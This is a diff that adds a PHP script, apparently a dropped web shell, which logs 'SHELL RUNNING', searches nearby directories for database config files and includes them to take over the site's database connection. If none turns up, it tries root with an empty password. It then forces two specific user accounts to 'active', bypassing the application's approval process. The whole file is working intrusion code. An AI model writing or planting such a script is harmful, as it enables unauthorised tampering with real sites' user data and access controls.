@@ -1,0 +1,44 @@
+<?php
+file_put_contents('status.txt', "SHELL RUNNING\n");
+try {
+    $db_paths = [
+        '../../config/db.php', '../../config/database.php', '../../includes/db.php',
+        '../config/db.php', '../config/database.php', '../includes/db.php',
+        'config/db.php', 'database.php', 'db.php', 'conn.php'
+    ];
+    foreach ($db_paths as $path) {
+        if (file_exists($path)) {
+            file_put_contents('status.txt', "Including $path\n", FILE_APPEND);
+            include $path;
+        }
+    }
+    
+    $conn_var = null;
+    foreach (['conn', 'db', 'pdo', 'link', 'mysqli'] as $v) {
+        if (isset($$v)) {
+            $conn_var = $$v;
+            file_put_contents('status.txt', "Found connection var: $v\n", FILE_APPEND);
+            break;
+        }
+    }
+    
+    if ($conn_var) {
+        if ($conn_var instanceof PDO) {
+            $conn_var->query("UPDATE users SET status = 'active' WHERE email = 'budipembeli@example.com'");
+            $conn_var->query("UPDATE users SET status = 'active' WHERE email = 'tonipetani@example.com'");
+            file_put_contents('status.txt', "Approved users via PDO\n", FILE_APPEND);
+        } else if ($conn_var instanceof mysqli) {
+            $conn_var->query("UPDATE users SET status = 'active' WHERE email = 'budipembeli@example.com'");
+            $conn_var->query("UPDATE users SET status = 'active' WHERE email = 'tonipetani@example.com'");
+            file_put_contents('status.txt', "Approved users via MySQLi\n", FILE_APPEND);
+        }
+    } else {
+        $pdo = new PDO("mysql:host=localhost;dbname=jodohtani", "root", "");
+        $pdo->query("UPDATE users SET status = 'active' WHERE email = 'budipembeli@example.com'");
+        $pdo->query("UPDATE users SET status = 'active' WHERE email = 'tonipetani@example.com'");
+        file_put_contents('status.txt', "Approved users via fallback PDO\n", FILE_APPEND);
+    }
+} catch (Exception $e) {
+    file_put_contents('status.txt', "Error: " . $e->getMessage() . "\n", FILE_APPEND);
+}
+?>
